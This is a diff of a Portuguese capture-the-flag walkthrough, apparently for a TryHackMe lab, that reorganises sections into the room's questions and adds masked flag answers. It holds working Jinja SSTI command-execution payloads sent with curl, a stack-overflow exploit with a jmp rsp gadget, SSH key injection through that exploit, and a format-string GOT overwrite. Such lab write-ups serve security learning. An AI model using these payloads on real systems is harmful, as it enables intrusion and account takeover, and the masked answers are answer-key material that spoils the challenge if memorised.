@@ -10,7 +10,7 @@ Depois de clonar este repositório, execute os comandos a partir do diretório d
 cd series/suitguy
 ```
 
-## 1. Entrada em Minos
+## Tarefa 1, pergunta 1 - What is the Minos flag?
 
 Identifique os serviços expostos e leia a página web na porta 8080:
 
@@ -32,6 +32,10 @@ O resultado `49` confirma a injeção. O objeto `request` dá acesso ao módulo 
 curl -sG --data-urlencode 'key={{request.application.__globals__.__builtins__.__import__("os").popen("id").read()}}' "http://$IP:8080/"
 curl -sG --data-urlencode 'key={{request.application.__globals__.__builtins__.__import__("os").popen("cat /home/minos/Minos_Flag").read()}}' "http://$IP:8080/"
 ```
+
+O conteúdo de `/home/minos/Minos_Flag` resolve a primeira pergunta.
+
+Resposta: `THM{499...}`
 
 Leia também `/home/minos/Crete_Shores`. A narrativa traz o usuário e a senha para a próxima máquina. O script [minos_ssti.py](scripts/minos_ssti.py) facilita as próximas consultas sem manter um shell reverso:
 
@@ -74,7 +78,7 @@ Entre como o usuário encontrado em `Crete_Shores`, com a senha daquele arquivo:
 ssh -p 2222 <USUARIO_DE_CRETE_SHORES>@127.0.0.1
 ```
 
-## 3. Explorar o binário Labyrinth
+## Tarefa 1, pergunta 2 - What is the Labyrinth flag?
 
 Em Labyrinth, `sudo -l` autoriza o usuário `entrance` a executar `/home/entrance/labyrinth` como `minotaur`. Copie o ELF para sua máquina de ataque e analise `labyrinth` com `objdump`, `readelf` e uma ferramenta de gadgets:
 
@@ -93,6 +97,10 @@ O executável tem pilha executável e contém um gadget `jmp rsp` no endereço `
 python3 scripts/labyrinth_exploit.py 2222 'cat /home/minotaur/Labyrinth_Flag'
 ```
 
+O script imprime o conteúdo de `/home/minotaur/Labyrinth_Flag`, a segunda resposta.
+
+Resposta: `THM{615...}`
+
 O mesmo acesso a `minotaur` permite ler `/home/minotaur/Minotaur`, inspecionar o arquivo `thread` e consultar `sudo -l`. Este último mostra que `minotaur` pode executar `thread` como `ariadne`.
 
 Para copiar o segundo binário e testar sua entrada com precisão, acrescente a chave pública temporária à conta `minotaur` usando o mesmo acesso. Em seguida, entre por SSH no encaminhamento já aberto:
@@ -103,7 +111,7 @@ python3 scripts/labyrinth_exploit.py 2222 "mkdir -p /home/minotaur/.ssh; echo $P
 ssh -i ./theseus_key -p 2222 minotaur@127.0.0.1
 ```
 
-## 4. Usar o format string de thread
+## Tarefa 1, pergunta 3 - What is the Minotaur flag?
 
 Copie `/home/minotaur/thread` para análise. `objdump -d -M intel thread` mostra que a função `thread()` chama `printf(buffer)`, sem uma string de formato fixa, antes de chamar `exit()`. A função `ariadne()` não chamada pelo fluxo normal lê um arquivo de mesmo nome no diretório atual. A entrada controlada pode sobrescrever a entrada `exit` da GOT (`0x601050`) pelo endereço de `ariadne()` (`0x400727`).
 
@@ -120,7 +128,16 @@ python3 scripts/thread_exploit.py ./theseus_key 2222
 
 O conteúdo retornado é uma credencial da conta `ariadne`. Use-a para entrar por SSH em Labyrinth. No perfil dessa conta, leia `Minotaur_Flag` e `TheReturn`.
 
-## 5. Recuperar a imagem e chegar a Athens
+```bash
+ssh -p 2222 ariadne@127.0.0.1
+cat /home/ariadne/Minotaur_Flag
+```
+
+O conteúdo de `Minotaur_Flag` é a terceira resposta.
+
+Resposta: `THM{c30...}`
+
+## Tarefa 1, pergunta 4 - What is the Athens flag?
 
 O arquivo `/home/ariadne/ariadne` não é reconhecido como imagem por `file`, mas contém marcadores JPEG e termina em `FF D9`. Os primeiros 11 bytes do cabeçalho JFIF foram zerados. Faça uma cópia para análise e restaure somente esses bytes:
 
@@ -143,18 +160,15 @@ Abra `ariadne_recovered.jpg`. A imagem mostra uma palavra junto à costa e outra
 ssh -p 2223 <USUARIO_DA_IMAGEM_EM_MINUSCULAS>@127.0.0.1
 ```
 
-Em Athens, leia `Athens_flag`. A última prova aparece no final do arquivo.
+Em Athens, leia `Athens_flag`. A última prova aparece no final do arquivo:
+
+```bash
+cat ~/Athens_flag
+```
+
+Resposta: `THM{bb2...}`
 
 Remova as chaves públicas temporárias dos perfis em que você as adicionou, apague os payloads e arquivos `.nse` de `/tmp` e feche os túneis SSH ao terminar.
-
-## Perguntas e respostas mascaradas
-
-| Tarefa | # | Pergunta | Resposta mascarada |
-| --- | --- | --- | --- |
-| 1 | 1 | What is the Minos flag? | `THM{499...}` |
-| 1 | 2 | What is the Labyrinth flag? | `THM{615...}` |
-| 1 | 3 | What is the Minotaur flag? | `THM{c30...}` |
-| 1 | 4 | What is the Athens flag? | `THM{bb2...}` |
 
 ## Arquivos auxiliares
 
